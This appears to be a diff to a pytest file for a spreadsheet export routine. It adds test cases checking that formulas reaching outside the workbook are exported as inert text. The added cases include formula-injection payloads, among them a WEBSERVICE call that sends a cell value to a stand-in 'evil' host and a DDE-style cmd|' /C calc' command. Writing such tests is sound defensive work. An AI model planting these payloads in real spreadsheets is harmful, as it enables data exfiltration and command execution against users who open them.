@@ -39,6 +39,14 @@ def _export(rows: list[list[str | float | int | None]]):
         r"=SUM('C:\Users\x\[book.xlsx]S'!A1:A3)",
         r"='\\evil.example\share\S'!A1",
         "='file:///etc/S'!A1",
+        # A '"' in a quoted sheet name must not open a string that hides the rest
+        # (security review of #912).
+        '=\'a"b\'!A1&WEBSERVICE("http://evil/?"&A2)',
+        "='a\"b'!A1&'\\\\host\\s\\[x.xlsx]S'!A1&\"z\"",
+        "='a\"b'!A1&cmd|' /C calc'!A0&\"z\"",
+        # An unbalanced quote: the formula cannot be read, so it is text.
+        '=SUM(A1)&"open',
+        "='open!A1",
     ],
 )
 def test_a_formula_that_reaches_outside_is_exported_as_text(formula: str) -> None:
@@ -59,6 +67,9 @@ def test_a_formula_that_reaches_outside_is_exported_as_text(formula: str) -> Non
         "=VLOOKUP(A1,Data!A:B,2,0)",
         "='P&L'!B4",
         '="[draft] "&A1',
+        "='it''s'!A1",
+        '="say ""hi"""&A1',
+        '="it\'s "&A1',
     ],
 )
 def test_a_formula_within_the_workbook_stays_a_formula(formula: str) -> None:
